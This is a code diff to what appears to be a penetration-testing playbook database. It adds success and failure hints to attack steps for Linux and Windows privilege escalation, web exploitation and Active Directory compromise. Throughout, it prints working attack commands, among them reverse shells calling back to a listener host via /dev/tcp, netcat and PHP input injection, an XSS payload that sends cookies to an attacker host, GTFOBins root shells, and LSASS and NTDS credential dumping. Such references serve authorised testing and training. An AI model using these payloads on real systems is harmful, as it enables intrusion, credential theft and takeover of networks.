           "Not checking GTFOBins (https://gtfobins.github.io/) for allowed sudo binary bypasses."
         ],
+        "ifSuccess": "Sudo command found! Look up binary on GTFOBins: `sudo find . -exec /bin/sh \\; -quit` to get root.",
+        "ifFailure": "Password required or no sudo rights. Proceed to SUID binary discovery.",
         "references": [
           "https://gtfobins.github.io/",
           "https://book.hacktricks.xyz/linux-hardening/privilege-escalation"
@@ -6872,7 +7214,12 @@ export const PLAYBOOKS: Playbook[] = [
         ],
         "category": "privesc",
         "playbookId": "linux-privesc",
-        "triggers": {}
+        "triggers": {
+          "requiresShell": true,
+          "os": [
+            "linux"
+          ]
+        }
       },
       {
         "id": "linux-suid-bins",
@@ -6893,6 +7240,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Ignoring non-standard custom binaries in `/opt/`, `/tmp/`, or `/usr/local/bin/`."
         ],
+        "ifSuccess": "Custom SUID found! Run `strings <binary>` or `ltrace <binary>` to inspect for unquoted path hijacking.",
+        "ifFailure": "Only standard SUID binaries found. Check capabilities and group memberships.",
         "references": [
           "https://gtfobins.github.io/"
         ],
@@ -6903,7 +7252,12 @@ export const PLAYBOOKS: Playbook[] = [
         ],
         "category": "privesc",
         "playbookId": "linux-privesc",
-        "triggers": {}
+        "triggers": {
+          "requiresShell": true,
+          "os": [
+            "linux"
+          ]
+        }
       },
       {
         "id": "linux-docker-escape",
@@ -6925,6 +7279,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "If alpine image is missing locally, run `docker images` to find any pre-installed container image."
         ],
+        "ifSuccess": "Immediate root access achieved inside host root filesystem mount!",
+        "ifFailure": "User not in docker group. Check LXD or capabilities.",
         "references": [
           "https://gtfobins.github.io/"
         ],
@@ -6935,7 +7291,12 @@ export const PLAYBOOKS: Playbook[] = [
         ],
         "category": "privesc",
         "playbookId": "linux-privesc",
-        "triggers": {}
+        "triggers": {
+          "requiresShell": true,
+          "os": [
+            "linux"
+          ]
+        }
       },
       {
         "id": "linux-caps-check",
@@ -6956,6 +7317,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Not checking GTFOBins Capabilities section for binary bypasses."
         ],
+        "ifSuccess": "Exploitable capability found! E.g. python3: `/usr/bin/python3 -c \"import os; os.setuid(0); os.system('/bin/bash')\"` gives root.",
+        "ifFailure": "No custom capabilities. Proceed to cron job and writable path inspection.",
         "references": [
           "https://gtfobins.github.io/"
         ],
@@ -6966,7 +7329,12 @@ export const PLAYBOOKS: Playbook[] = [
         ],
         "category": "privesc",
         "playbookId": "linux-privesc",
-        "triggers": {}
+        "triggers": {
+          "requiresShell": true,
+          "os": [
+            "linux"
+          ]
+        }
       }
     ]
   },
@@ -6976,7 +7344,9 @@ export const PLAYBOOKS: Playbook[] = [
     "kind": "service",
     "category": "privesc",
     "description": "Fast reference for weaponizing native signed operating system binaries on Windows (LOLBAS) and Linux (GTFOBins) for file transfers, proxying, and stealthy code execution.",
-    "triggers": {},
+    "triggers": {
+      "requiresShell": true
+    },
     "tags": [
       "lolbas",
       "gtfobins",
@@ -7001,12 +7371,16 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Payload `.sct` must contain XML scriptlet format with VBScript or JScript payload."
         ],
+        "ifSuccess": "Payload executed via signed Microsoft binary!",
+        "ifFailure": "Outbound HTTP traffic blocked. Test bitsadmin or rundll32.",
         "references": [
           "https://lolbas-project.github.io/"
         ],
         "category": "privesc",
         "playbookId": "lolbas-gtfobins",
-        "triggers": {}
+        "triggers": {
+          "requiresShell": true
+        }
       },
       {
         "id": "gtfobins-linux-breakout",
@@ -7025,12 +7399,16 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Check https://gtfobins.github.io/ for the full searchable list of over 400 binaries."
         ],
+        "ifSuccess": "Root shell spawned!",
+        "ifFailure": "Check Linux capabilities (`getcap -r / 2>/dev/null`).",
         "references": [
           "https://gtfobins.github.io/"
         ],
         "category": "privesc",
         "playbookId": "lolbas-gtfobins",
-        "triggers": {}
+        "triggers": {
+          "requiresShell": true
+        }
       }
     ]
   },
@@ -7040,7 +7418,12 @@ export const PLAYBOOKS: Playbook[] = [
     "kind": "service",
     "category": "privesc",
     "description": "Methodology for escalating privileges via specialized Windows built-in groups and user rights: Backup Operators, DNSAdmins, Server Operators, Print Operators, and SeDebugPrivilege.",
-    "triggers": {},
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "windows"
+      ]
+    },
     "tags": [
       "windows",
       "privesc",
@@ -7066,12 +7449,19 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Download `sam.hive` and `system.hive` to Kali and dump with `impacket-secretsdump -sam sam.hive -system system.hive LOCAL`."
         ],
+        "ifSuccess": "Local Administrator NTLM hashes extracted! Use Pass-the-Hash to login.",
+        "ifFailure": "If on Domain Controller, use `diskshadow` or `robocopy /b` to copy `C:\\Windows\\NTDS\\ntds.dit`.",
         "references": [
           "https://lolbas-project.github.io/"
         ],
         "category": "privesc",
         "playbookId": "win-priv-groups",
-        "triggers": {}
+        "triggers": {
+          "requiresShell": true,
+          "os": [
+            "windows"
+          ]
+        }
       },
       {
         "id": "win-dnsadmins-dll",
@@ -7090,12 +7480,19 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Host payload DLL on an unauthenticated SMB share (e.g. `impacket-smbserver share /tmp -smb2support`)."
         ],
+        "ifSuccess": "DNS Server restarted and loaded your DLL as NT AUTHORITY\\SYSTEM!",
+        "ifFailure": "Access denied stopping DNS. Server might reboot on schedule or wait for admin.",
         "references": [
           "https://lolbas-project.github.io/"
         ],
         "category": "privesc",
         "playbookId": "win-priv-groups",
-        "triggers": {}
+        "triggers": {
+          "requiresShell": true,
+          "os": [
+            "windows"
+          ]
+        }
       },
       {
         "id": "win-sedebug-lsass",
@@ -7114,12 +7511,19 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "On Kali, parse the dump with `pypykatz lsa minidump lsass.dmp`."
         ],
+        "ifSuccess": "LSASS dumped! Extracted cleartext passwords and Kerberos tickets.",
+        "ifFailure": "Windows Defender or PPL (Protected Process Light) blocking LSASS access. Use Task Manager GUI dump or Nanodump.",
         "references": [
           "https://lolbas-project.github.io/"
         ],
         "category": "privesc",
         "playbookId": "win-priv-groups",
-        "triggers": {}
+        "triggers": {
+          "requiresShell": true,
+          "os": [
+            "windows"
+          ]
+        }
       },
       {
         "id": "win-server-operators-service",
@@ -7138,12 +7542,19 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Put spaces after `binPath=` (e.g. `binPath= \"...\"`)."
         ],
+        "ifSuccess": "User added to Administrators! Open new shell with administrative privileges.",
+        "ifFailure": "Service disabled. Try alternate services like `Fax`, `Spooler`, or `WerSvc`.",
         "references": [
           "https://lolbas-project.github.io/"
         ],
         "category": "privesc",
         "playbookId": "win-priv-groups",
-        "triggers": {}
+        "triggers": {
+          "requiresShell": true,
+          "os": [
+            "windows"
+          ]
+        }
       }
     ]
   },
@@ -7153,7 +7564,12 @@ export const PLAYBOOKS: Playbook[] = [
     "kind": "service",
     "category": "privesc",
     "description": "Comprehensive methodology for escalating privileges on Windows machines. Covers SeImpersonate (Potato attacks), Unquoted Service Paths, Modifiable Services, and AlwaysInstallElevated MSI.",
-    "triggers": {},
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "windows"
+      ]
+    },
     "tags": [
       "windows",
       "privesc",
@@ -7182,6 +7598,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Ignoring `SeImpersonatePrivilege`; service accounts like `iis apppool\\...` or `LOCAL SERVICE` almost always have it enabled."
         ],
+        "ifSuccess": "`SeImpersonatePrivilege` is Enabled! Proceed directly to GodPotato / SweetPotato exploit.",
+        "ifFailure": "Token not present. Proceed to service and registry inspection.",
         "references": [
           "https://lolbas-project.github.io/"
         ],
@@ -7192,7 +7610,12 @@ export const PLAYBOOKS: Playbook[] = [
         ],
         "category": "privesc",
         "playbookId": "windows-privesc",
-        "triggers": {}
+        "triggers": {
+          "requiresShell": true,
+          "os": [
+            "windows"
+          ]
+        }
       },
       {
         "id": "win-godpotato-exploit",
@@ -7214,6 +7637,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Target OS version determines potato flavor: Windows 10/Server 2019+ use `GodPotato`, older use `JuicyPotato`."
         ],
+        "ifSuccess": "Elevated to SYSTEM! Execute reverse shell: `GodPotato-NET4.exe -cmd \"nc.exe {{LHOST|10.10.14.2}} 4444 -e cmd.exe\"`",
+        "ifFailure": "Potato blocked. Check Unquoted Service Paths.",
         "references": [
           "https://lolbas-project.github.io/"
         ],
@@ -7224,7 +7649,12 @@ export const PLAYBOOKS: Playbook[] = [
         ],
         "category": "privesc",
         "playbookId": "windows-privesc",
-        "triggers": {}
+        "triggers": {
+          "requiresShell": true,
+          "os": [
+            "windows"
+          ]
+        }
       },
       {
         "id": "win-unquoted-services",
@@ -7244,6 +7674,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Path must contain spaces (e.g. `Program Files`) without surrounding quotation marks."
         ],
+        "ifSuccess": "Unquoted path found! Drop payload at `C:\\Program Files\\Custom.exe` and restart service.",
+        "ifFailure": "No unquoted paths. Check AlwaysInstallElevated registry keys.",
         "references": [
           "https://lolbas-project.github.io/"
         ],
@@ -7254,7 +7686,12 @@ export const PLAYBOOKS: Playbook[] = [
         ],
         "category": "privesc",
         "playbookId": "windows-privesc",
-        "triggers": {}
+        "triggers": {
+          "requiresShell": true,
+          "os": [
+            "windows"
+          ]
+        }
       },
       {
         "id": "win-always-install-elevated",
@@ -7274,6 +7711,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Must be enabled in BOTH `HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer` AND `HKCU\\...`."
         ],
+        "ifSuccess": "SYSTEM reverse shell received on Kali listener!",
+        "ifFailure": "AlwaysInstallElevated not enabled. Check SAM registry backup dumps.",
         "references": [
           "https://lolbas-project.github.io/"
         ],
@@ -7284,7 +7723,12 @@ export const PLAYBOOKS: Playbook[] = [
         ],
         "category": "privesc",
         "playbookId": "windows-privesc",
-        "triggers": {}
+        "triggers": {
+          "requiresShell": true,
+          "os": [
+            "windows"
+          ]
+        }
       }
     ]
   },
@@ -7332,6 +7776,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Always test alternate API prefixes like /api, /rest, /graphql, /v1, /v2, /internal/api."
         ],
+        "ifSuccess": "API endpoints or Swagger documentation identified! Review API definitions for authentication schemas.",
+        "ifFailure": "No common routes discovered. Inspect client-side JavaScript files for hidden API paths.",
         "references": [
           "https://github.com/assetnote/kiterunner",
           "https://portswigger.net/web-security/api-testing"
@@ -7366,6 +7812,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Try common GraphQL endpoints if /graphql fails: /api/graphql, /v1/graphql, /query, /api."
         ],
+        "ifSuccess": "Schema dump obtained! Analyze types and mutations for unauthorized actions (e.g. deleteUser, updateRole).",
+        "ifFailure": "Introspection disabled by configuration. Try field suggestion fuzzing with clairvoyance or inql.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/graphql"
         ],
@@ -7400,6 +7848,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "When testing alg: none, try none, None, NONE, and nOnE with empty signature trailing dot (header.payload.)."
         ],
+        "ifSuccess": "Signature bypassed or HMAC key cracked! Forge token with role admin, is_admin true.",
+        "ifFailure": "Server strictly verifies RS256/ES256 signatures. Check JWKS injection or key confusion attacks.",
         "references": [
           "https://github.com/ticarpi/jwt_tool",
           "https://portswigger.net/web-security/jwt"
@@ -7434,6 +7884,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "If integer IDs are rejected, test GUIDs, email addresses, or base64 decoded parameters."
         ],
+        "ifSuccess": "Unauthorized access to other users data confirmed (BOLA)!",
+        "ifFailure": "Endpoint enforces strict ownership checks. Test PUT/DELETE methods for mutation bypasses.",
         "references": [
           "https://owasp.org/API-Security/editions/2023/en/0xa1-broken-object-level-authorization/"
         ],
@@ -7491,6 +7943,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "For best results with sub-millisecond precision, use Burp Suite Turbo Intruder single-packet attack."
         ],
+        "ifSuccess": "Race condition validated! Balances or limits bypassed via simultaneous requests.",
+        "ifFailure": "Backend implements atomic database transactions (SELECT FOR UPDATE) or distributed locks.",
         "references": [
           "https://portswigger.net/web-security/race-conditions"
         ],
@@ -7521,6 +7975,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "If rate limiting is enforced per IP, try headers X-Forwarded-For: 127.0.0.1 or rotate IP addresses."
         ],
+        "ifSuccess": "2FA bypassed! Full account takeover completed without user authenticator device.",
+        "ifFailure": "Rate limiting blocks after 5 attempts. Test for response manipulation in Burp Proxy.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/2fa-bypass"
         ],
@@ -7551,6 +8007,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Test array parameters, negative quantities (quantity -1), and currency mismatches."
         ],
+        "ifSuccess": "Server trusted client-side pricing or accepted negative numbers!",
+        "ifFailure": "Price verified against server database. Test coupon stacking logic.",
         "references": [
           "https://portswigger.net/web-security/logic-flaws"
         ],
@@ -7607,6 +8065,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Ensure you test authenticated endpoints where private PII or API tokens are returned."
         ],
+        "ifSuccess": "Critical CORS misconfiguration found! Host exploit PoC on attacker server to exfiltrate user data.",
+        "ifFailure": "Origin strictly whitelisted. Test prefix/suffix bypasses.",
         "references": [
           "https://portswigger.net/web-security/cors"
         ],
@@ -7637,6 +8097,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "If endpoint accepts JSON, test if content-type can be relaxed or if CORS preflight is bypassed (text/plain or multipart)."
         ],
+        "ifSuccess": "Target account email or password modified upon victim visiting attacker page!",
+        "ifFailure": "Protected by CSRF tokens or SameSite=Lax.",
         "references": [
           "https://portswigger.net/web-security/csrf"
         ],
@@ -7668,6 +8130,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Use wss:// for TLS encrypted WebSocket endpoints."
         ],
+        "ifSuccess": "WebSocket connection established with arbitrary Origin! Steal real-time notifications or chat transcripts.",
+        "ifFailure": "Server rejected connection due to mismatched Origin header or missing CSRF token in handshake query.",
         "references": [
           "https://portswigger.net/web-security/websockets/cross-site-websocket-hijacking"
         ],
@@ -7727,6 +8191,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Free WPScan API tokens provide CVE descriptions. Without a token, only public component detection runs."
         ],
+        "ifSuccess": "Vulnerable plugin or user list found! Search Exploit-DB or spray passwords (`wpscan --passwords rockyou.txt`).",
+        "ifFailure": "WordPress not detected or XML-RPC blocked.",
         "references": [
           "https://github.com/wpscanteam/wpscan"
         ],
@@ -7759,6 +8225,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Tomcat manager requires `manager-gui` or `manager-script` role."
         ],
+        "ifSuccess": "Reverse shell deployed! Trigger with `curl http://{{TARGET}}:{{PORT|8080}}/shell/` with a netcat listener running on port 4444.",
+        "ifFailure": "Tomcat manager credentials invalid. Password spray `/manager/html` with `tomcat`, `admin`, `role1`, `root`.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/tomcat"
         ],
@@ -7792,6 +8260,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "In `/actuator/env`, passwords are masked with `******`. Download `/actuator/heapdump` to recover the unmasked plaintext strings."
         ],
+        "ifSuccess": "Database credentials or application secrets recovered!",
+        "ifFailure": "Actuators protected or disabled (`management.endpoints.web.exposure.include=none`).",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/spring-actuators"
         ],
@@ -7825,6 +8295,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Requires CSRF crumb header if CSRF protection is enabled (`curl -s -u admin:password 'http://target:8080/crumbIssuer/api/json'`)."
         ],
+        "ifSuccess": "Remote command execution achieved! Spawn reverse shell using Groovy socket wrapper.",
+        "ifFailure": "Jenkins requires administrative authentication or script console disabled.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/jenkins"
         ],
@@ -7883,6 +8355,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Not URL-encoding delimiters: `;` is `%3B`, `&` is `%26`, `|` is `%7C`, space is `%20` or `+`."
         ],
+        "ifSuccess": "Direct command injection confirmed! Proceed to reverse shell execution.",
+        "ifFailure": "Input sanitized. Test space bypasses with `${IFS}`.",
         "references": [
           "https://portswigger.net/web-security/os-command-injection"
         ],
@@ -7915,6 +8389,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "On Windows machines, use `%ProgramFiles:~10,1%` or redirection operators (`type<file.txt`) instead of `${IFS}`."
         ],
+        "ifSuccess": "Space filter bypassed! Use `${IFS}` to structure reverse shell payload.",
+        "ifFailure": "Character filter active. Use Base64 pipe execution.",
         "references": [
           "https://portswigger.net/web-security/os-command-injection"
         ],
@@ -7947,6 +8423,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Starting command before launching your netcat listener: `nc -lvnp 4444`."
         ],
+        "ifSuccess": "Interactive reverse shell received on Kali! Stabilize TTY shell.",
+        "ifFailure": "Outbound TCP connection blocked. Try HTTP/DNS out-of-band reverse shell.",
         "references": [
           "https://portswigger.net/web-security/os-command-injection"
         ],
@@ -8008,6 +8486,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Not using `--plugins-detection aggressive` if passive mode misses custom plugins."
         ],
+        "ifSuccess": "Vulnerable plugin found! Search Exploit-DB for public Metasploit/Python exploit.",
+        "ifFailure": "No vulnerable plugins. Try password bruteforce on `xmlrpc.php` or `wp-login.php`.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/wordpress"
         ],
@@ -8041,6 +8521,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Test default Tomcat credentials: `tomcat:s3cret`, `admin:admin`, `tomcat:tomcat`, `admin:password`."
         ],
+        "ifSuccess": "Java reverse shell spawned on Kali listener! Stabilize shell.",
+        "ifFailure": "Manager access denied (403/401). Check AJP port 8009 (Ghostcat CVE-2020-1938).",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/tomcat"
         ],
@@ -8075,6 +8557,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "To spawn a reverse shell, execute: `String host=\"{{LHOST|10.10.14.2}}\";int port=4444;Process p=new ProcessBuilder(\"/bin/bash\",\"-i\").redirectErrorStream(true).start();...`."
         ],
+        "ifSuccess": "Command executed! Spawn interactive reverse shell.",
+        "ifFailure": "Script console restricted. Check for unauthenticated CLI / CVE-2024-23897.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/jenkins"
         ],
@@ -8107,6 +8591,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Ensure target endpoint is an executable `.cgi` or `.sh` script inside `/cgi-bin/`."
         ],
+        "ifSuccess": "Shellshock RCE confirmed! Trigger reverse shell: `/bin/bash -i >& /dev/tcp/{{LHOST|10.10.14.2}}/4444 0>&1`.",
+        "ifFailure": "CGI script not vulnerable or bash patched. Check other web endpoints.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web/cgi"
         ],
@@ -8165,6 +8651,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Filter default 404 response sizes or words with -fs or -fw to eliminate false positives."
         ],
+        "ifSuccess": "Hidden panels, backups, or endpoints found! Proceed to inspect sensitive assets.",
+        "ifFailure": "WAF blocking rate. Reduce rate (-p 0.1) or switch to Feroxbuster.",
         "references": [
           "https://github.com/ffuf/ffuf"
         ],
@@ -8196,6 +8684,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "You MUST filter the default response size (-fs) or word count (-fw) representing the default catch-all page."
         ],
+        "ifSuccess": "Discovered valid virtual host! Add to /etc/hosts and scan web application.",
+        "ifFailure": "No virtual hosts detected. Ensure testing both HTTP and HTTPS.",
         "references": [
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web#vhost-discovery"
         ],
@@ -8227,6 +8717,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Test JSON parameter mode (-m JSON) on API routes."
         ],
+        "ifSuccess": "Hidden parameters found! Test for LFI, Command Injection, or SQL Injection.",
+        "ifFailure": "No parameters found on entry script. Test individual discovered sub-paths.",
         "references": [
           "https://github.com/s0md3v/Arjun"
         ],
@@ -8284,6 +8776,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Not testing URL-encoded bypasses (`..%2f..%2f`) or double encoding (`%252e%252e%252f`)."
         ],
+        "ifSuccess": "LFI confirmed! Read user accounts, source code, and configuration files.",
+        "ifFailure": "Blocked or not vulnerable. Test PHP base64 filter wrapper.",
         "references": [
           "https://github.com/swisskyrepo/PayloadsAllTheThings",
           "https://portswigger.net/web-security"
@@ -8319,6 +8813,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Including the `.php` extension in resource parameter if the application automatically appends `.php`."
         ],
+        "ifSuccess": "Source code recovered! Inspect for hardcoded database passwords, API keys, and admin credentials.",
+        "ifFailure": "Filter wrapper blocked. Test Apache access log poisoning.",
         "references": [
           "https://github.com/swisskyrepo/PayloadsAllTheThings"
         ],
@@ -8351,6 +8847,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Requires `allow_url_include` to be enabled in `php.ini`."
         ],
+        "ifSuccess": "Direct RCE achieved! Spawn reverse shell: `curl -X POST --data \"<?php system('bash -i >& /dev/tcp/{{LHOST|10.10.14.2}}/4444 0>&1'); ?>\" \"{{TARGET_URL}}/index.php?page=php://input\"`",
+        "ifFailure": "php://input refused. Test Apache/Nginx log poisoning.",
         "references": [
           "https://github.com/swisskyrepo/PayloadsAllTheThings"
         ],
@@ -8383,6 +8881,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Using browser URL bar to inject PHP code; browsers URL-encode `<` and `>`, breaking PHP execution. Use `nc` or `curl`."
         ],
+        "ifSuccess": "Log poisoned and command executed! Spawn reverse shell with parameter `&c=...`.",
+        "ifFailure": "Log file not readable by www-data. Check SSH auth log `/var/log/auth.log` poisoning.",
         "references": [
           "https://github.com/swisskyrepo/PayloadsAllTheThings"
         ],
@@ -8443,6 +8943,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Not inspecting raw HTTP response headers for internal framework details (e.g. `X-Powered-By`)."
         ],
+        "ifSuccess": "Identified web stack! Check for known CVEs for the specific CMS/framework versions.",
+        "ifFailure": "Generic response. Proceed to directory and virtual host discovery.",
         "references": [
           "https://portswigger.net/web-security",
           "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web"
@@ -8485,6 +8987,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Not fuzzing file extensions (`-e .php,.txt,.bak,.json`); hidden backup files are high-value targets."
         ],
+        "ifSuccess": "Discovered hidden paths! Browse to discovered endpoints and inspect source code.",
+        "ifFailure": "No directories found. Test alternative wordlists (e.g. `common.txt` or `directory-list-2.3-medium.txt`).",
         "references": [
           "https://portswigger.net/web-security"
         ],
@@ -8524,6 +9028,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Forgetting to add newly discovered virtual hosts to `/etc/hosts` on your attacking machine."
         ],
+        "ifSuccess": "Virtual host found! Add to `/etc/hosts` and scan the newly mapped application.",
+        "ifFailure": "No virtual hosts configured. Proceed to parameter fuzzing and web vulnerability testing.",
         "references": [
           "https://portswigger.net/web-security"
         ],
@@ -8564,6 +9070,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Testing only GET requests; some parameters are only processed via POST body."
         ],
+        "ifSuccess": "Input parameter found! Test for LFI (`?page=`), Command Injection (`?cmd=`), and SQLi (`?id=`).",
+        "ifFailure": "No parameters found. Inspect JavaScript source files for client-side API endpoints.",
         "references": [
           "https://portswigger.net/web-security"
         ],
@@ -8628,6 +9136,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Not testing comment variations for different database engines: MySQL (`-- -`, `#`), MSSQL (`--`), SQLite (`--`)."
         ],
+        "ifSuccess": "Bypassed authentication! Use session cookie in browser to access admin dashboard.",
+        "ifFailure": "Login failed. Try manual UNION-based SQLi discovery.",
         "references": [
           "https://portswigger.net/web-security/sql-injection"
         ],
@@ -8660,6 +9170,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Column indexing is 1-based; if ORDER BY 5 errors but ORDER BY 4 succeeds, you have 4 columns."
         ],
+        "ifSuccess": "Column count identified! Proceed to UNION SELECT banner and credential dumping.",
+        "ifFailure": "No error returned. Test boolean-based blind or time-based blind SQLi.",
         "references": [
           "https://portswigger.net/web-security/sql-injection"
         ],
@@ -8693,6 +9205,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Not passing session cookies with `--cookie` when scanning authenticated endpoints."
         ],
+        "ifSuccess": "Database dumped! Extract password hashes and crack with Hashcat.",
+        "ifFailure": "WAF blocking SQLMap requests. Add `--tamper=space2comment,between` flags.",
         "references": [
           "https://portswigger.net/web-security/sql-injection"
         ],
@@ -8726,6 +9240,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "Requires writable directory permission in webroot or database administrative privileges."
         ],
+        "ifSuccess": "Operating system shell spawned! Proceed to privilege escalation.",
+        "ifFailure": "File write permission denied. Manually inspect extracted database credentials.",
         "references": [
           "https://portswigger.net/web-security/sql-injection"
         ],
@@ -8783,6 +9299,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "If `<script>` tags are stripped, use image event handler: `<img src=x onerror=\"fetch('http://{{LHOST}}:8000/?c='+document.cookie)\">`."
         ],
+        "ifSuccess": "Session cookie captured! Import cookie into browser to hijack administrator account.",
+        "ifFailure": "Cookie has `HttpOnly` flag. Try keylogger payload or form credential phishing.",
         "references": [
           "https://portswigger.net/web-security/cross-site-scripting"
         ],
@@ -8840,6 +9358,8 @@ export const PLAYBOOKS: Playbook[] = [
         "commonMistakes": [
           "On Windows targets, query `file:///c:/windows/system32/drivers/etc/hosts`."
         ],
+        "ifSuccess": "System files disclosed! Read application source code and credentials.",
+        "ifFailure": "Response does not reflect entity value. Test Blind Out-of-Band XXE.",
         "references": [
           "https://portswigger.net/web-security/xxe"
         ],
@@ -8880,6 +9400,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "User must have `Replicating Directory Changes` rights (Domain Admins, Enterprise Admins, or delegated sync accounts)."
     ],
+    "ifSuccess": "Domain-wide compromise! Captured Administrator and krbtgt NTLM hashes.",
+    "ifFailure": "Insufficient replication privileges. Check BloodHound for ACL abuse paths to Domain Admin.",
     "references": [
       "https://wadcoms.github.io/"
     ],
@@ -8918,6 +9440,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Passing the LM hash; place a colon before the 32-character NTLM hash: `-hashes :31d6cfe...`."
     ],
+    "ifSuccess": "Interactive Administrator shell spawned over WMI!",
+    "ifFailure": "WMI blocked. Try `impacket-psexec` or `evil-winrm -H {{HASH}}`.",
     "references": [
       "https://wadcoms.github.io/"
     ],
@@ -8956,6 +9480,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Turn off `SMB = Off` and `HTTP = Off` in `/etc/responder/Responder.conf` if using ntlmrelayx instead."
     ],
+    "ifSuccess": "NetNTLMv2 hash captured! Crack with Hashcat mode 5600.",
+    "ifFailure": "No broadcast traffic. Trigger artificial SMB traffic with `xp_dirtree` or browser UNC paths.",
     "references": [
       "https://wadcoms.github.io/"
     ],
@@ -8995,6 +9521,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Standard user must have permission to create a machine account (`MachineAccountQuota` > 0)."
     ],
+    "ifSuccess": "Full Domain Controller takeover! Dumped all domain credentials.",
+    "ifFailure": "Domain Controller is patched (post-Nov 2021 update). Test AD CS or DCSync.",
     "references": [
       "https://wadcoms.github.io/"
     ],
@@ -9032,6 +9560,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Request TGT with `gettgtpkinit.py` using the base64 certificate to get DC Kerberos ticket."
     ],
+    "ifSuccess": "Domain Controller certificate acquired! Generate Golden Ticket with krbtgt.",
+    "ifFailure": "EPA (Extended Protection for Authentication) enabled on AD CS or MS-EFSRPC filtered.",
     "references": [
       "https://wadcoms.github.io/"
     ],
@@ -9072,6 +9602,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Not supplying `-dc-ip` if DNS is unable to resolve Domain Controller FQDN."
     ],
+    "ifSuccess": "Vulnerable ESC template found! Request administrative certificate.",
+    "ifFailure": "No ESC1-ESC4 templates found. Check Web Enrollment NTLM relay (ESC8).",
     "references": [
       "https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/ad-certificates/"
     ],
@@ -9112,6 +9644,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Ensure template name and CA name match exact casing from `certipy find` output."
     ],
